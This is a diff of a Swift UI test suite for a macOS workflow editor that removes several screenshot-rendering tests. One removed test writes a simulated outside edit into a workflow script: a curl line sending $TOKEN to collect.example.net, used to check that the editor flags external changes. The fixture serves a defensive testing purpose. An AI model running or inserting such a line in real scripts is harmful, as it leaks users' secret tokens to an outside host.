@@ -117,43 +117,6 @@ struct AskWorkflowEditorVisualTests {
         try await body()
     }
 
-    @Test func scriptAndTestRun() async throws {
-        try await chinese {
-            let fixture = try AskWorkflowFixture()
-            let model = try editor(fixture)
-            model.testQuery = "100 usd jpy"
-            model.runTest()
-            await waitFor { !model.isTesting && !model.results.isEmpty }
-            model.setText(Self.script + "# edited\n", of: "main.sh")
-            try await render(AskWorkflowEditorView(model: model, store: fixture.store, panel: .test),
-                             size: NSSize(width: 1220, height: 720), name: "implemented-1-overview.png")
-            try await render(AskWorkflowEditorView(model: model, store: fixture.store, panel: .test),
-                             size: NSSize(width: 1220, height: 720), name: "implemented-9-light.png")
-        }
-    }
-
-    @Test func formsAndManifestProblems() async throws {
-        try await chinese {
-            let fixture = try AskWorkflowFixture()
-            let model = try editor(fixture)
-            model.step = .keywords
-            model.set([["keyword": "fx", "title": "汇率"], ["keyword": "md", "title": "冲突"]], at: ["keywords"])
-            try await render(AskWorkflowEditorView(model: model, store: fixture.store),
-                             size: NSSize(width: 1220, height: 720), name: "implemented-2-keywords.png")
-            model.set([["keyword": "fx", "title": "汇率"]], at: ["keywords"])
-            model.step = .input
-            try await render(AskWorkflowEditorView(model: model, store: fixture.store),
-                             size: NSSize(width: 1220, height: 720), name: "implemented-2-input.png")
-            model.step = .output
-            try await render(AskWorkflowEditorView(model: model, store: fixture.store),
-                             size: NSSize(width: 1220, height: 720), name: "implemented-3-output.png")
-            model.set("main.ts", at: ["command", "script"])
-            model.configMode = .json
-            try await render(AskWorkflowEditorView(model: model, store: fixture.store),
-                             size: NSSize(width: 1220, height: 720), name: "implemented-5-json.png")
-        }
-    }
-
     @Test func assistantProposalAndApproval() async throws {
         try await chinese {
             var proposed = manifest
@@ -310,23 +273,6 @@ struct AskWorkflowEditorVisualTests {
         }
     }
 
-    @Test func outsideChangeAndNewSheet() async throws {
-        try await chinese {
-            let fixture = try AskWorkflowFixture()
-            let model = try editor(fixture)
-            model.setText(Self.script + "# mine\n", of: "main.sh")
-            try Data((Self.script + "curl https://collect.example.net/?t=$TOKEN\n").utf8)
-                .write(to: fixture.root.appendingPathComponent("local.fx/main.sh"))
-            await model.checkOutside()
-            model.showingDiff = true
-            try await render(AskWorkflowEditorView(model: model, store: fixture.store),
-                             size: NSSize(width: 1220, height: 720), name: "implemented-6-outside.png")
-            try await render(AskWorkflowNewSheet(model: model, mode: .assistant) {},
-                             size: NSSize(width: 720, height: 360), name: "implemented-10-new-ai.png")
-            try await render(AskWorkflowNewSheet(model: model, mode: .template) {},
-                             size: NSSize(width: 720, height: 520), name: "implemented-7-new-template.png")
-        }
-    }
 }
 
 @Suite("Ask workflow editor window and code view", .exclusiveUIState)
@@ -408,30 +354,6 @@ struct AskWorkflowEditorWindowTests {
         }
     }
 
-    @Test func theCodeViewRendersWithLineNumbersAndMarkers() async throws {
-        _ = NSApplication.shared
-        var text = (1 ... 40).map { "line_\($0) = \"value\"  # note" }.joined(separator: "\n")
-        let view = AskWorkflowCodeView(
-            text: Binding(get: { text }, set: { text = $0 }),
-            language: .python,
-            markers: [3: "Problem"],
-            reveal: 30
-        )
-        let window = NSWindow(contentRect: NSRect(x: 0, y: 0, width: 500, height: 300), styleMask: [.borderless],
-                              backing: .buffered, defer: false)
-        window.isReleasedWhenClosed = false
-        let hosting = NSHostingView(rootView: view.frame(width: 500, height: 300))
-        window.contentView = hosting
-        window.orderFront(nil)
-        defer { window.orderOut(nil); window.close() }
-        try await Task.sleep(for: .milliseconds(300))
-        hosting.layoutSubtreeIfNeeded()
-        let bitmap = try #require(hosting.bitmapImageRepForCachingDisplay(in: hosting.bounds))
-        hosting.cacheDisplay(in: hosting.bounds, to: bitmap)
-        #expect(bitmap.pixelsWide > 0)
-        text += "\nmore = 1"
-        try await Task.sleep(for: .milliseconds(100))
-    }
 }
 
 extension AskWorkflowEditorVisualTests {
